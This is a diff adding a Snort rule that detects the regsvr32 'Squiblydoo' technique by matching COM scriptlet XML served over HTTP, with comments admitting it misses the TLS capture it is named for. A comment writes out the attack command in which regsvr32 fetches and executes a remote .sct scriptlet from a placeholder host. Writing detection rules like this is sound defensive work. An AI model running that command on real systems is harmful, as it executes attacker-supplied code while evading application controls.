@@ -1,0 +1,11 @@
+# T1218.010-System_Binary_Proxy_Execution-TLS - Snort 3.7.3.0 rules by snort-G3 (issue #91 batch 3, blind writer, snort-rule-generator v1.9.0 unattended). sids 1091520-1091589, rev 1.
+# Lab traces: ~/experiments/attack-us26-b3/traces (G3 labs, see lab/shared/G3/README.md). Report: rulegen/snort-G3.md.
+# Capture metadata says TLS. Over TLS only the SNI is visible and no defensible signal exists; this rule covers the CLEARTEXT-HTTP variant of the same technique (lab g3-http-c2 regsvr32) and is expected to MISS the TLS capture.
+
+# 1091550 - T1218.010 Regsvr32 remote COM scriptlet (.sct) fetch, cleartext variant
+# Attack: the attacker runs regsvr32 /s /n /u /i:http://host/file.sct scrobj.dll ("Squiblydoo"); regsvr32 downloads a COM scriptlet over HTTP and scrobj.dll executes its script, proxying execution through a signed Windows binary.
+# Signal: HTTP server to client, response body containing "<scriptlet" followed by "<registration"; distinctive because COM scriptlet XML is almost never served to clients outside this abuse.
+# Sources: https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/; https://attack.mitre.org/techniques/T1218/010/; detection: ET Open sid 2024551 Likely Malicious Windows SCT Download (https://rules.emergingthreats.net/open/snort-2.9.0/emerging-all.rules)
+# References: ATT&CK T1218.010; CVE none found
+# Thresholds: none.
+alert http any any -> any any ( msg:"US26 T1218.010 COM scriptlet (.sct) served over HTTP (regsvr32 Squiblydoo, cleartext variant)"; flow:to_client,established; file_data; content:"<scriptlet",nocase,fast_pattern; content:"<registration",nocase,distance 0; classtype:trojan-activity; reference:url,attack.mitre.org/techniques/T1218/010/; reference:url,lolbas-project.github.io/lolbas/Binaries/Regsvr32/; sid:1091550; rev:1; )
